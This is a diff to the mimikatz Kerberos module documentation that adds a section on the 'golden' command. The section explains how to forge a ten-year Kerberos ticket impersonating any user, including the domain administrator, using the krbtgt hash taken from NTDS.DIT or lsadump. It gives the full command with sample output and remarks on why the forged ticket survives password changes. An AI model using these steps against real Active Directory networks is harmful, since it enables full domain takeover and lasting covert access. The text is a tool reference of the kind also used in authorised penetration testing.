@@ -1,6 +1,43 @@
 This module can be used without any privilege. It permits to play with official Microsoft Kerberos API - http://msdn.microsoft.com/library/windows/desktop/aa378099.aspx - and to create offline 'Golden tickets', _free, long duration_ `TGT` tickets for any users :smile:
 
-> Commands: [ptt](#ptt), [list](#list), [tgt](#tgt), [purge](#purge), [golden](#golden)
+> Commands: [golden](#golden), [ptt](#ptt), [list](#list), [tgt](#tgt), [purge](#purge)
+
+## golden
+> Willy Wonka's choice
+
+This command create a long duration Kerberos ticket, a `TGT` for 10 years, for any user you want (eg: the domain administrator :triumph:).
+
+**Arguments:**
+* `/user` - the username you want to impersonate, keep in mind that Administrator is not the only name for this well-known account.
+* `/domain` - the fully qualified domain name (eg: `chocolate.local`).
+* `/sid` - the SID of the **domain** (eg: `S-1-5-21-130452501-2365100805-3685010670`).
+* `/krbtgt` - the `NTLM` hash of the `krbtgt` account (from `NTDS.DIT` or `lsadump::samrpc /patch`).
+* `/id` - _optional_ - the id of the user - default is 500 for the well-known Administrator.
+* `/groups` - _optional_ - id of groups the user belongs (first is primary group) - default is : 513,512,520,518,519 for the well-known Administrator's groups.
+* `/ticket` - _optional_ - filename for output the ticket.
+
+```
+mimikatz # kerberos::golden /user:utilisateur /domain:chocolate.local /sid:S-1-5-21-130452501-2365100805-3685010670 /krbtgt:310b643c5316c8c3c70a10cfb17e2e31 /id:1107 /groups:513 /ticket:utilisateur.chocolate.kirbi
+User      : utilisateur
+Domain    : chocolate.local
+SID       : S-1-5-21-130452501-2365100805-3685010670
+User Id   : 1107
+Groups Id : *513
+krbtgt    : 310b643c5316c8c3c70a10cfb17e2e31
+-> Ticket : utilisateur.chocolate.kirbi
+
+ * PAC generated
+ * PAC signed
+ * EncTicketPart generated
+ * EncTicketPart encrypted
+ * KrbCred generated
+
+Final Ticket Saved to file !
+```
+**Remarks:**
+* password changing/smartcard usage does not invalidate Golden Ticket;
+* this ticket is not emitted by the real KDC, it's not related to ciphering methods allowed;
+* `NTLM` hash of `krbtgt` account is never changed automatically.
 
 ## ptt
 > Pass-The-Ticket
@@ -61,5 +98,3 @@ Purges all tickets of the current session.
 mimikatz # kerberos::purge
 Ticket(s) purge for current session is OK
 ````
-
-## golden
